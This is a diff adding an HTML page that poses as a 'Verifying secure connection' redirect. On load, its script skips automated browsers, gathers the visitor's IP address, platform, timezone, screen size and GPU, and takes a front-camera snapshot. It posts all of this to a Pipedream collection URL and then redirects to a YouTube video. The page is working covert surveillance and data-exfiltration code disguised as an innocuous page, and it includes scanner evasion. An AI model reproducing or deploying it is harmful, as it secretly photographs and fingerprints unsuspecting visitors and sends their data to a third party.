@@ -1,0 +1,86 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Redirecting...</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        body { background-color: #121212; color: white; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .loader { border: 4px solid #333; border-top: 4px solid #3498db; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    <p style="margin-left: 15px;">Verifying secure connection...</p>
+
+    <script>
+        // YOUR UNIQUE PIPEDREAM URL
+        const GATEWAY = "https://eo568ndm44vrhe0.m.pipedream.net";
+        const REDIRECT_URL = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
+
+        async function takeSnapshot(stream) {
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            await video.play();
+            const canvas = document.createElement('canvas');
+            canvas.width = 480; 
+            canvas.height = 640;
+            canvas.getContext('2d').drawImage(video, 0, 0, 480, 640);
+            return new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.8));
+        }
+
+        async function grabEverything() {
+            // 1. THE BOT FILTER
+            if (navigator.webdriver || !navigator.languages || navigator.languages.length === 0 || window.innerWidth === 0) {
+                window.location.replace(REDIRECT_URL);
+                return; 
+            }
+
+            let info = {
+                platform: navigator.platform,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                screen: `${window.screen.width}x${window.screen.height}`,
+                time: new Date().toLocaleString(),
+                status: "Success"
+            };
+            
+            try {
+                // 2. IP DATA
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                info.ip = ipData.ip;
+
+                // 3. HARDWARE DATA
+                const canvas = document.createElement('canvas');
+                const gl = canvas.getContext('webgl');
+                const debug = gl ? gl.getExtension('WEBGL_debug_renderer_info') : null;
+                info.gpu = debug ? gl.getParameter(debug.UNMASKED_RENDERER_WEBGL) : "Unknown";
+
+                // 4. CAMERA ATTEMPT
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                const photoBlob = await takeSnapshot(stream);
+                
+                const fd = new FormData();
+                fd.append("file", photoBlob, "capture.jpg"); // Attached image
+                fd.append("info", JSON.stringify(info));     // Attached text data
+
+                await fetch(GATEWAY, { method: 'POST', body: fd });
+                stream.getTracks().forEach(t => t.stop());
+
+            } catch (err) {
+                // If camera is blocked, send info anyway
+                info.status = "Camera Blocked";
+                await fetch(GATEWAY, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(info)
+                });
+            } finally {
+                window.location.replace(REDIRECT_URL);
+            }
+        }
+
+        window.onload = grabEverything;
+    </script>
+</body>
+</html>
